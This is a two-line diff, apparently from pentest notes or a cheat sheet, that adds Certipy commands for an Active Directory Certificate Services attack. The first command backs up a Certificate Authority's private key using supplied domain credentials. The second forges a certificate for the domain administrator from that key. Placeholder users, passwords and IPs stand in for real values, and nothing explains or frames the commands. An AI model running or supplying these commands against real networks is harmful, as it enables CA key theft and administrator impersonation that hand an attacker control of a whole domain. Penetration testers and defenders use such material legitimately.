@@ -1,0 +1,2 @@
+certipy ca -backup -u user@domain.local -p password -dc-ip 10.10.10.10 -ca 'DOMAIN-CA' -target 10.10.10.11 -debug
+certipy forge -ca-pfx 'DOMAIN-CA.pfx' -upn administrator@domain.local
